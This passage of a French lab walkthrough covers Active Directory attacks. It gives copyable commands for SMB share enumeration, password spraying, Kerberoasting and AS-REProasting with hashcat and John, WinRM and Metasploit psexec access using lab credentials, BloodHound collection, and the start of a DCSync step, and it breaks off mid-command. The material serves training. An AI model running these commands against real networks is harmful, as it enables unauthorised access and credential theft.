+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">smbclient<span class="w"> </span>-L<span class="w"> </span><span class="s2">"//</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span>-N
+</code></pre></section><p>Accéder au share <code>Common</code> :</p>
+<span class="cmd-anchor" id="cmd-1575"></span><div class="cmd-reference">CMD-1575 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">smbclient<span class="w"> </span><span class="s2">"//</span><span class="nv">$ip</span><span class="s2">/Common"</span><span class="w"> </span>-N
+</code></pre></section><p>Dans le lab, le document montre un partage <code>Common</code> accessible sans authentification.</p>
+<table>
+<thead>
+<tr>
+<th>Vérification</th>
+<th>Pourquoi</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Shares anonymes</td>
+<td>Fuite de fichiers</td>
+</tr>
+<tr>
+<td>Scripts</td>
+<td>Credentials / configuration</td>
+</tr>
+<tr>
+<td>Documents</td>
+<td>Informations utilisateurs</td>
+</tr>
+<tr>
+<td>Fichiers <code>.ps1</code></td>
+<td>Potentiels secrets / scripts d’administration</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<div class="phase-mark" data-part="16–26">Exploitation et accès initial</div><h2 class="anchor-heading" id="16-exploitation">16. Exploitation</h2>
+<p>Le document passe ensuite de l’énumération à l’exploitation des mauvaises configurations découvertes.</p>
+<hr/>
+<h2 class="anchor-heading" id="17-creation-d-une-user-list">17. Création d’une User List</h2><blockquote><p>Vérifier que le fichier utilisateur ne contient que les noms de comptes et non les préfixes LDAP ; la sortie du grep historique peut nécessiter un nettoyage.</p></blockquote>
+<p>Commande :</p>
+<span class="cmd-anchor" id="cmd-1576"></span><div class="cmd-reference">CMD-1576 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span>--dc-ip<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span>-U<span class="w"> </span>--full<span class="w"> </span><span class="p">|</span><span class="w"> </span><span class="se">\</span>
+grep<span class="w"> </span>-iE<span class="w"> </span><span class="s2">"sAMAccountName"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>tee<span class="w"> </span><span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span>
+</code></pre></section><p>But :</p>
+<span class="cmd-anchor" id="cmd-1577"></span><div class="cmd-reference">CMD-1577 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">AD enumeration
+   ↓
+Userlist.txt
+   ↓
+Password spray
+</code></pre></section><hr/>
+<h2 class="anchor-heading" id="18-password-spray-attack">18. Password Spray Attack</h2>
+<h3 class="anchor-heading" id="18-1-kerberos-avec-kerbrute">18.1 Kerberos avec Kerbrute</h3>
+<span class="cmd-anchor" id="cmd-1578"></span><div class="cmd-reference">CMD-1578 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./kerbrute<span class="w"> </span>passwordspray<span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--dc<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span>
+</code></pre></section><p>But : tester <strong>un mot de passe commun contre plusieurs comptes</strong>, plutôt que de tester une grande liste de mots de passe contre un seul compte.</p>
+<hr/>
+<h2 class="anchor-heading" id="19-password-spray-via-smb">19. Password Spray via SMB</h2>
+<span class="cmd-anchor" id="cmd-1579"></span><div class="cmd-reference">CMD-1579 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">crackmapexec<span class="w"> </span>smb<span class="w"> </span><span class="nv">$ip</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span>
+</code></pre></section><p>Le screenshot montre des statuts de type :</p>
+<span class="cmd-anchor" id="cmd-1580"></span><div class="cmd-reference">CMD-1580 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">STATUS_LOGON_FAILURE
+Pwn3d!
+</code></pre></section><p><code>Pwn3d!</code> indique qu’un compte possède des privilèges élevés suffisants dans le contexte CrackMapExec.</p>
+<hr/>
+<h2 class="anchor-heading" id="20-password-spray-via-winrm">20. Password Spray via WinRM</h2>
+<span class="cmd-anchor" id="cmd-1581"></span><div class="cmd-reference">CMD-1581 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">crackmapexec<span class="w"> </span>winrm<span class="w"> </span><span class="nv">$ip</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span>
+</code></pre></section><p>Cette méthode permet d’identifier les comptes pouvant s’authentifier sur WinRM.</p>
+<hr/>
+<h2 class="anchor-heading" id="21-kerberoast-attack">21. Kerberoast Attack</h2>
+<p>Le document demande un TGS pour un compte de service avec SPN.</p>
+<span class="cmd-anchor" id="cmd-1582"></span><div class="cmd-reference">CMD-1582 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./GetUserSPNs.py<span class="w"> </span><span class="se">\</span>
+-request<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/</span><span class="nv">$user</span><span class="s2">:</span><span class="nv">$password</span><span class="s2">"</span>
+</code></pre></section><p>Résultat attendu : récupération d’un ticket Kerberos exploitable hors ligne.</p>
+<hr/>
+<h2 class="anchor-heading" id="22-cracking-du-ticket-kerberoast">22. Cracking du ticket Kerberoast</h2>
+<p>Hashcat :</p>
+<span class="cmd-anchor" id="cmd-1583"></span><div class="cmd-reference">CMD-1583 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">hashcat<span class="w"> </span>-a<span class="w"> </span><span class="m">0</span><span class="w"> </span>-m<span class="w"> </span><span class="m">13100</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$tgsfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$wordlist</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--force
+</code></pre></section><table>
+<thead>
+<tr>
+<th>Option</th>
+<th>Rôle</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>-a 0</code></td>
+<td>Dictionary attack</td>
+</tr>
+<tr>
+<td><code>-m 13100</code></td>
+<td>Kerberos TGS-REP etype 23</td>
+</tr>
+<tr>
+<td><code>kerbticket.txt</code></td>
+<td>Hash/ticket</td>
+</tr>
+<tr>
+<td><code>PasswordList.txt</code></td>
+<td>Wordlist</td>
+</tr>
+<tr>
+<td><code>--force</code></td>
+<td>Forcer l’exécution</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 class="anchor-heading" id="23-as-reproast-attack">23. AS-REProast Attack</h2>
+<p>Commande :</p>
+<span class="cmd-anchor" id="cmd-1584"></span><div class="cmd-reference">CMD-1584 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./GetNPUsers.py<span class="w"> </span>-request<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">/"</span>
+</code></pre></section><p>Le document montre un compte vulnérable dont un hash AS-REP est renvoyé.</p>
+<hr/>
+<h2 class="anchor-heading" id="24-cracking-as-rep-avec-john">24. Cracking AS-REP avec John</h2>
+<span class="cmd-anchor" id="cmd-1585"></span><div class="cmd-reference">CMD-1585 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">john<span class="w"> </span><span class="s2">"</span><span class="nv">$asrepfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--wordlist<span class="o">=</span><span class="s2">"</span><span class="nv">$wordlist</span><span class="s2">"</span>
+</code></pre></section><p>Le document utilise John the Ripper pour casser le secret associé.</p>
+<hr/>
+<h2 class="anchor-heading" id="25-initial-access-evil-winrm-py">25. Initial Access — Evil-WinRM-Py</h2><blockquote><p>Client Python choisi : evil-winrm-py remplace le client Ruby de cet exemple. Les options -i, -u et -p sont conservées, mais -n devient --no-colors. Vérifier <code>evil-winrm-py --help</code> pour votre version. <a href="https://github.com/adityatelange/evil-winrm-py/blob/main/docs/usage.md" rel="noopener" target="_blank">Guide officiel du client Python</a>.</p></blockquote>
+<p>Avec credentials récupérés :</p>
+<span class="cmd-anchor" id="cmd-1586"></span><div class="cmd-reference">CMD-1586 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">evil-winrm-py<span class="w"> </span><span class="se">\</span>
+-i<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--no-colors
+</code></pre></section><p>Objectif :</p>
+<table>
+<thead>
+<tr>
+<th>Élément</th>
+<th>Détail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Protocole</td>
+<td>WinRM</td>
+</tr>
+<tr>
+<td>Machine</td>
+<td>Domain Controller</td>
+</tr>
+<tr>
+<td>Auth</td>
+<td>Username/password</td>
+</tr>
+<tr>
+<td>Résultat</td>
+<td>Shell PowerShell distant</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 class="anchor-heading" id="26-initial-access-metasploit-psexec">26. Initial Access — Metasploit PsExec</h2><blockquote><p>Bloc conservé comme exemple historique. msfconsole ne développe pas les variables Bash : les valeurs restent écrites explicitement.</p></blockquote>
+<p>Lancement :</p>
+<span class="cmd-anchor" id="cmd-1587"></span><div class="cmd-reference">CMD-1587 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">msfconsole
+</code></pre></section><p>Module :</p>
+<span class="cmd-anchor" id="cmd-1588"></span><div class="cmd-reference">CMD-1588 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">use exploit/windows/smb/psexec
+</code></pre></section><p>Configuration :</p>
+<span class="cmd-anchor" id="cmd-1589"></span><div class="cmd-reference">CMD-1589 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">set RHOST 192.168.192.142
+set SMBUser user1
+set SMBPass Password@123
+exploit
+</code></pre></section><p>Le screenshot montre l’obtention d’une session Meterpreter.</p>
+<hr/>
+<div class="phase-mark" data-part="27–31">LDAP authentifié et BloodHound</div><h2 class="anchor-heading" id="27-bloodhound-and-authenticated-enumeration">27. BloodHound and Authenticated Enumeration</h2>
+<p>Une fois des credentials valides obtenus, le document effectue une <strong>nouvelle phase d’énumération authentifiée</strong>.</p>
+<p>Point clé :</p>
+<blockquote>
+<p>Certaines informations ne sont visibles qu’après authentification et n’étaient pas disponibles pendant l’énumération anonyme.</p>
+</blockquote>
+<hr/>
+<h2 class="anchor-heading" id="28-authenticated-ldap-enumeration-computers">28. Authenticated LDAP Enumeration — Computers</h2>
+<span class="cmd-anchor" id="cmd-1590"></span><div class="cmd-reference">CMD-1590 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-C
+</code></pre></section><p>But : énumérer les objets ordinateur.</p>
+<p>Le screenshot montre des systèmes de type :</p>
+<span class="cmd-anchor" id="cmd-1591"></span><div class="cmd-reference">CMD-1591 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">DC
+PC1
+PC2
+</code></pre></section><p>avec leurs versions Windows.</p>
+<hr/>
+<h2 class="anchor-heading" id="29-unconstrained-delegation">29. Unconstrained Delegation</h2>
+<p>Commande :</p>
+<span class="cmd-anchor" id="cmd-1592"></span><div class="cmd-reference">CMD-1592 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--unconstrained-computer
+</code></pre></section><p>But : identifier les machines configurées avec <strong>unconstrained delegation</strong>.</p>
+<p>Le document montre plusieurs objets ordinateurs retournés.</p>
+<hr/>
+<h2 class="anchor-heading" id="30-bloodhound-depuis-kali">30. BloodHound depuis Kali</h2>
+<p>Collecte :</p>
+<span class="cmd-anchor" id="cmd-1593"></span><div class="cmd-reference">CMD-1593 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">bloodhound-python<span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-c<span class="w"> </span>All<span class="w"> </span><span class="se">\</span>
+-dc<span class="w"> </span><span class="s2">"</span><span class="nv">$dchost</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-ns<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span>
+</code></pre></section><blockquote>
+<p><strong>Note :</strong> le PDF utilise <code>thecyborg.lb</code> dans cette commande alors que le domaine est présenté ailleurs comme <code>thecyborg.lab</code>. Cette différence est conservée car elle apparaît dans la source.</p>
+</blockquote>
+<p>Lancement Neo4j :</p>
+<span class="cmd-anchor" id="cmd-1594"></span><div class="cmd-reference">CMD-1594 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">neo4j<span class="w"> </span>console
+</code></pre></section><p>Lancement BloodHound :</p>
+<p><em>Bloc technique identique fusionné : <span class="historic-ref" title="Référence historique externe à ce résumé">voir CMD-1550 (référence historique hors fiche)</span>.</em></p>
+<hr/>
+<h2 class="anchor-heading" id="31-bloodhound-informations-collectees">31. BloodHound — informations collectées</h2>
+<p>Le screenshot montre la collecte de catégories comme :</p>
+<span class="cmd-anchor" id="cmd-1595"></span><div class="cmd-reference">CMD-1595 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">users
+groups
+computers
+domains
+GPOs
+containers
+sessions
+local groups
+ACLs
+object properties
+</code></pre></section><p>Le <strong>graphe de la page 17 du PDF</strong> visualise les relations entre utilisateurs, groupes, machines et le domaine.</p>
+<p>Objectif :</p>
+<span class="cmd-anchor" id="cmd-1596"></span><div class="cmd-reference">CMD-1596 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">AD objects
+   ↓
+relationships
+   ↓
+attack paths
+   ↓
+privilege escalation / lateral movement
+</code></pre></section><hr/>
+<div class="phase-mark" data-part="32–38">DCSync, Responder et identifiants</div><h2 class="anchor-heading" id="32-credential-harvest">32. Credential Harvest</h2>
+<p>Le document décrit deux grandes méthodes :</p>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>But</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>DCSync</td>
+<td>Extraire les hashes du domaine</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>Capturer des authentifications NTLMv2</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 class="anchor-heading" id="33-dcsync-attack">33. DCSync Attack</h2>
+<p>Avant DCSync, le document vérifie l’appartenance à <code>Domain Admins</code>.</p>
+<span class="cmd-anchor" id="cmd-1597"></span><div class="cmd-reference">CMD-1597 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>./windapsearch.py<span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
